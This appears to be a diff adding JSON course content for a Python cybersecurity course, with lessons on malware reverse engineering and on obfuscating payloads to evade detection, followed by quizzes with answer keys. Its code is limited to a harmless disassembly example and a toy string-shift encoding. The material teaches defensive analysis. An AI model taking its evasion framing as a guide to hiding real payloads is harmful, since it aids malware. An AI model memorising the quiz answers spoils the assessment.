+            "summary": "Reverse engineering involves analyzing malware binaries to understand how they work internally. Python can assist by automating parts of this analysis and interacting with disassembly outputs.\n\nKey Concepts:\n\nDisassembler: Converts binary code to assembly for human analysis.\n\nDecompilation: Attempts to revert binary to high-level code.\n\nControl Flow Analysis: Understand program logic and branching.\n\nPython Tools:\n\ncapstone: Lightweight disassembler library.\n\nunicorn: Emulate CPU instructions to test code execution.\n\npydbg: Python debugger for malware testing.\n\nExample: Simple disassembly with Capstone:\n\nfrom capstone import *\n\nCODE = b\"\\x55\\x48\\x8b\\x05\\xb8\\x13\\x00\\x00\"\nmd = Cs(CS_ARCH_X86, CS_MODE_64)\nfor i in md.disasm(CODE, 0x1000):\n    print(f\"0x{i.address:x}:\\t{i.mnemonic}\\t{i.op_str}\")\n\nKey Points:\n\nReverse engineering helps uncover hidden functionality.\n\nDangerous code should only be run in emulated environments.\n\nUnderstanding assembly and CPU instructions is critical for deep analysis.",
+            "resources": [],
+            "quiz": [
+              {"question": "Reverse engineering helps:", "options": ["Delete malware automatically", "Understand internal behavior", "Encrypt files", "Scan network ports"], "answer": "Understand internal behavior"},
+              {"question": "Python capstone library is used for:", "options": ["Network scanning", "Disassembly of binaries", "Password cracking", "Automating browser tasks"], "answer": "Disassembly of binaries"}
+            ]
+          },
+          {
+            "id": "lesson_5",
+            "title": "Advanced Exploit Development and Obfuscation",
+            "summary": "At the expert level, Python can be used to develop exploits that evade detection and mimic real-world attacks. This involves obfuscation, payload encoding, and defensive bypass techniques.\n\nConcepts:\n\nCode Obfuscation: Making scripts harder to read.\n\nEncryption/Encoding: Protect payload from detection.\n\nPolymorphic Malware: Changes appearance every time it runs to evade detection.\n\nPython Example: Simple string obfuscation for payload:\n\npayload = \"malicious_command\"\nencoded = \"\".join([chr(ord(c) + 2) for c in payload])\ndecoded = \"\".join([chr(ord(c) - 2) for c in encoded])\nprint(\"Encoded:\", encoded)\nprint(\"Decoded:\", decoded)\n\nKey Points:\n\nObfuscation is important for testing defensive systems.\n\nAlways test in lab environments.\n\nCombines knowledge from modules on exploits, payloads, and networking.",
+            "resources": [],
+            "quiz": [
+              {"question": "Obfuscation is used to:", "options": ["Speed up Python code", "Make code harder to detect", "Scan networks", "Monitor processes"], "answer": "Make code harder to detect"},
+              {"question": "Polymorphic malware:", "options": ["Never changes", "Changes to evade detection", "Encrypts networks", "Opens web browsers"], "answer": "Changes to evade detection"}
+            ]
+          }
+        ]
+      },
+      {
+        "id": "python_cybersecurity_expert_final_module",
+        "title": "Course Final Quiz",
+        "lessons": [
+          {
+            "id": "python_cybersecurity_expert_final_lesson",
+            "title": "Python Cybersecurity Expert Final Quiz (25 Questions)",
+            "summary": "Final Expert-Level Quiz. Score 75% (19/25) to pass.",
+            "resources": [],
+            "quiz": [
+              {"question": "Python is commonly used in cybersecurity because:", "options": ["It is slow and inefficient", "It allows rapid scripting and automation", "It cannot interact with network protocols", "It cannot read binary files"], "answer": "It allows rapid scripting and automation"},
+              {"question": "Malware analysis in Python often begins with:", "options": ["Dynamic analysis only", "Static analysis", "Exploit development", "Decompilation"], "answer": "Static analysis"},
+              {"question": "Which Python library is used to analyze Windows PE headers?", "options": ["capstone", "pefile", "pyshark", "scapy"], "answer": "pefile"},
+              {"question": "A sandbox is:", "options": ["A live network", "A safe, isolated environment", "A type of malware", "A Python function"], "answer": "A safe, isolated environment"},
+              {"question": "Dynamic analysis differs from static analysis because:", "options": ["It examines files without running them", "It observes runtime behavior", "It generates file hashes only", "It only works on text files"], "answer": "It observes runtime behavior"},
+              {"question": "Which Python library captures network packets for malware analysis?", "options": ["pyshark", "pefile", "hashlib", "os"], "answer": "pyshark"},
+              {"question": "What is the purpose of hashlib in malware analysis?", "options": ["Monitor processes", "Generate file hashes to identify malware", "Capture network traffic", "Decode assembly"], "answer": "Generate file hashes to identify malware"},
+              {"question": "Reverse engineering helps:", "options": ["Delete malware automatically", "Understand internal behavior", "Scan Wi-Fi networks", "Encrypt files"], "answer": "Understand internal behavior"},
+              {"question": "Which Python library helps disassemble binaries?", "options": ["scapy", "capstone", "pandas", "pydbg"], "answer": "capstone"},
+              {"question": "Code obfuscation is used to:", "options": ["Make code faster", "Make code harder to detect", "Reduce memory usage", "Monitor processes"], "answer": "Make code harder to detect"},
+              {"question": "Polymorphic malware:", "options": ["Never changes", "Changes form to evade detection", "Encrypts traffic only", "Only targets Linux"], "answer": "Changes form to evade detection"},
+              {"question": "What is a Trojan?", "options": ["Malware that replicates itself", "Malware disguised as legitimate software", "Malware that monitors networks", "Malware that encrypts backups"], "answer": "Malware disguised as legitimate software"},
+              {"question": "psutil library is used to:", "options": ["Monitor processes", "Encrypt malware payloads", "Decode binaries", "Generate hashes"], "answer": "Monitor processes"},
+              {"question": "Subprocess in Python is often used in dynamic analysis to:", "options": ["Execute malware safely in sandbox", "Generate hashes", "Capture network traffic", "Obfuscate payloads"], "answer": "Execute malware safely in sandbox"},
+              {"question": "Static analysis includes:", "options": ["Running malware in sandbox", "Inspecting file headers and strings", "Monitoring CPU usage", "Network sniffing"], "answer": "Inspecting file headers and strings"},
+              {"question": "Which Python library can emulate CPU instructions for malware testing?", "options": ["unicorn", "scapy", "pandas", "hashlib"], "answer": "unicorn"},
+              {"question": "What is a PE file?", "options": ["Python Executable", "Windows Portable Executable", "Packet Encoder", "Process Emulator"], "answer": "Windows Portable Executable"},
+              {"question": "Dynamic analysis is risky because:", "options": ["It slows Python scripts", "Malware could escape if sandbox is compromised", "It doesn't show behavior", "It only works on Linux"], "answer": "Malware could escape if sandbox is compromised"},
+              {"question": "Which Python library is used for debugging malware execution?", "options": ["pydbg", "capstone", "scapy", "pefile"], "answer": "pydbg"},
+              {"question": "A virus differs from a worm because:", "options": ["Virus self-replicates automatically", "Worm needs user execution", "Virus attaches to files", "Worm never spreads"], "answer": "Virus attaches to files"},
+              {"question": "Which Python tool is used for pattern matching in malware detection?", "options": ["yara-python", "scapy", "capstone", "psutil"], "answer": "yara-python"},
+              {"question": "Malware strings can reveal:", "options": ["Encrypted network traffic", "Suspicious commands or URLs", "CPU usage", "Network ports"], "answer": "Suspicious commands or URLs"},
+              {"question": "What is the primary goal of malware reverse engineering?", "options": ["Create malware", "Understand functionality and behavior", "Obfuscate payloads", "Monitor traffic"], "answer": "Understand functionality and behavior"},
+              {"question": "Exploit development often uses which obfuscation method?", "options": ["File compression", "Payload encoding", "Process monitoring", "Network scanning"], "answer": "Payload encoding"},
+              {"question": "A real Python malware analysis workflow includes:", "options": ["Reading headers -> Monitoring processes -> Network analysis", "Running malware directly", "Encrypting payload", "Automating exploits"], "answer": "Reading headers -> Monitoring processes -> Network analysis"}
+            ]
+          }
+        ]
+      }
+    ]
+  }
+]
